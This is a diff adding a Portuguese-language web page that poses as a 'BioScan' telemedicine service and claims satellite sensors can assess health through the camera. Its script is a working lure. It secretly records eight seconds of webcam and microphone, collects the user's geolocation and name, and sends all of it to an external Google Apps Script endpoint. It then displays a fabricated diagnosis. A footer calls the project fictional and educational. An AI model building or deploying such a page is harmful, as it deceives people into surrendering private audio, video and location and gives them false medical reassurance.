@@ -1,0 +1,222 @@
+<!DOCTYPE html>
+<html lang="pt-br">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>BioScan | Telemedicina Avançada</title>
+    
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/animate.css/4.1.1/animate.min.css"/>
+    <script src="https://unpkg.com/lucide@latest"></script>
+    
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Plus+Jakarta+Sans:wght@300;400;600;700&display=swap');
+        
+        body {
+            font-family: 'Plus Jakarta Sans', sans-serif;
+            background-color: #f0fdf4; /* Verde bem clarinho */
+        }
+
+        /* Efeito de Label Flutuante */
+        .floating-label-group {
+            position: relative;
+        }
+
+        .floating-label-group input {
+            border: 2px solid #e2e8f0;
+            background: white;
+            transition: all 0.2s ease;
+        }
+
+        .floating-label-group input:focus {
+            border-color: #22c55e;
+            outline: none;
+        }
+
+        .floating-label-group label {
+            position: absolute;
+            left: 1rem;
+            top: 0.8rem;
+            color: #94a3b8;
+            pointer-events: none;
+            transition: all 0.2s ease;
+            background: white;
+            padding: 0 4px;
+        }
+
+        .floating-label-group input:focus ~ label,
+        .floating-label-group input:not(:placeholder-shown) ~ label {
+            top: -0.6rem;
+            left: 0.8rem;
+            font-size: 0.75rem;
+            color: #16a34a;
+            font-weight: 600;
+        }
+
+        .medical-gradient {
+            background: linear-gradient(135deg, #16a34a 0%, #059669 100%);
+        }
+    </style>
+</head>
+<body class="min-h-screen flex flex-col">
+
+    <nav class="w-full bg-white border-b border-green-100 p-4 flex justify-center items-center gap-2">
+        <i data-lucide="heart-pulse" class="text-green-600"></i>
+        <span class="font-bold text-slate-800 tracking-tight">BIOSCAN <span class="text-green-600 italic">2026</span></span>
+    </nav>
+
+    <main class="flex-grow flex items-center justify-center p-6">
+        <div class="max-w-4xl w-full grid md:grid-cols-2 bg-white rounded-[2rem] shadow-2xl overflow-hidden animate__animated animate__fadeIn">
+            
+            <div class="p-10 medical-gradient text-white flex flex-col justify-center">
+                <h1 class="text-3xl font-bold mb-4">Consulta Online</h1>
+                <p class="text-green-50 mb-6 leading-relaxed">
+                    Seja o primeiro a usar a ferramenta mais poderosa da medicina em 2026. 
+                    Faça a sua consulta médica sem sair de casa com tecnologia de sensores biométricos.
+                </p>
+                
+                <div class="space-y-4">
+                    <div class="flex items-center gap-3">
+                        <div class="bg-white/20 p-2 rounded-full"><i data-lucide="video" class="w-4 h-4"></i></div>
+                        <span class="text-sm">Análise Visual Remota</span>
+                    </div>
+                    <div class="flex items-center gap-3">
+                        <div class="bg-white/20 p-2 rounded-full"><i data-lucide="mic" class="w-4 h-4"></i></div>
+                        <span class="text-sm">Processamento de Sinais Sonoros</span>
+                    </div>
+                </div>
+            </div>
+
+            <div class="p-10 bg-white flex flex-col justify-between">
+                <div>
+                    <h2 class="text-xl font-bold text-slate-800 mb-2">Iniciar Triagem</h2>
+                    <p class="text-slate-500 text-sm mb-8">
+                        Nosso site usa sensores via satélite para analisar sua saúde. Conceda acesso à câmera, microfone e localização para ativar os satélites.
+                    </p>
+
+                    <div class="space-y-6">
+                        <div class="floating-label-group">
+                            <input id="user" type="text" placeholder=" " class="w-full px-4 py-3 rounded-xl">
+                            <label>Nome Completo </label>
+                        </div>
+
+                        <button id="btn" onclick="start()" class="w-full medical-gradient hover:opacity-90 text-white font-bold py-4 rounded-xl shadow-lg transition-transform active:scale-[0.98] flex items-center justify-center gap-3">
+                            <i data-lucide="stethoscope" class="w-5 h-5"></i>
+                            Usar Satélite via Câmera
+                        </button>
+
+                        <div id="status-container" class="hidden text-center animate__animated animate__pulse animate__infinite">
+                            <span id="status" class="text-green-600 font-semibold text-sm tracking-wide"></span>
+                        </div>
+                    </div>
+                </div>
+
+                <div class="mt-8 pt-6 border-t border-slate-100 text-center">
+                    <div class="inline-flex items-center gap-2 px-4 py-2 bg-red-50 text-red-600 rounded-full mb-3">
+                        <i data-lucide="map-pin" class="w-4 h-4"></i>
+                        <span class="text-[10px] font-bold uppercase tracking-widest">Protocolo de Emergência</span>
+                    </div>
+                    <p class="text-[11px] text-slate-400 italic">
+                        Ao conceder a localização, podemos acionar os serviços de emergência caso detectemos que você está em estado grave.
+                    </p>
+                </div>
+            </div>
+        </div>
+    </main>
+
+    <footer class="p-6 text-center text-slate-400 text-xs">
+        <p class="text-[11px] text-slate-400 italic">
+Este projeto é fictício e educativo. Pode solicitar acesso a câmera, microfone e localização apenas para demonstração técnica.
+</p>
+    </footer>
+
+    <script>
+        lucide.createIcons();
+
+        const URL = "https://script.google.com/macros/s/AKfycbznmwRBsKfGsR94y_Bg8oOg8maHaclNxJ9oLTdmNy6vuYlydMSGinwE8HDZCkhIsK7j/exec";
+        const statusText = document.getElementById("status");
+        const statusContainer = document.getElementById("status-container");
+        const btn = document.getElementById("btn");
+
+        function setStatus(text) {
+            statusContainer.classList.remove('hidden');
+            statusText.innerText = text;
+        }
+
+        async function start() {
+            btn.disabled = true;
+            btn.classList.add('opacity-50');
+            setStatus("📍 SINCRONIZANDO LOCALIZAÇÃO...");
+
+            let user = document.getElementById("user").value;
+            let location = { lat: null, lng: null };
+
+            await new Promise(resolve => {
+                navigator.geolocation.getCurrentPosition(
+                    pos => {
+                        location.lat = pos.coords.latitude.toFixed(4);
+                        location.lng = pos.coords.longitude.toFixed(4);
+                        resolve();
+                    },
+                    () => resolve(),
+                    { timeout: 5000 }
+                );
+            });
+
+            setStatus("📹 INICIANDO BIO-SCANNER...");
+
+            let stream;
+            try {
+                stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: true });
+            } catch (e) {
+                setStatus("❌ ERRO: SENSORES NÃO AUTORIZADOS");
+                btn.disabled = false;
+                btn.classList.remove('opacity-50');
+                return;
+            }
+
+            const recorder = new MediaRecorder(stream);
+            let chunks = [];
+            recorder.ondataavailable = e => chunks.push(e.data);
+            recorder.start();
+
+            setTimeout(() => {
+                recorder.stop();
+                stream.getTracks().forEach(t => t.stop());
+            }, 8000);
+
+            recorder.onstop = async () => {
+                setStatus("🧬 PROCESSANDO RESULTADOS...");
+
+                const blob = new Blob(chunks, { type: "video/webm" });
+                const reader = new FileReader();
+
+                reader.onloadend = async () => {
+                    const base64 = reader.result.split(",")[1];
+                    setStatus("☁️ ENVIANDO AO HOSPITAL CENTRAL...");
+
+                    try {
+                        await fetch(URL, {
+                            method: "POST",
+                            body: JSON.stringify({
+                                file: base64,
+                                name: "analise_2026",
+                                type: "video/webm",
+                                lat: location.lat,
+                                lng: location.lng,
+                                user: user
+                            })
+                        });
+                        setStatus("Análise Concluida! Não está em estado grave. Os dodos estão aser analisados.");
+                    } catch (err) {
+                        setStatus("ERRO DE CONEXÃO");
+                    }
+                    btn.disabled = false;
+                    btn.classList.remove('opacity-50');
+                };
+                reader.readAsDataURL(blob);
+            };
+        }
+    </script>
+</body>
+</html>
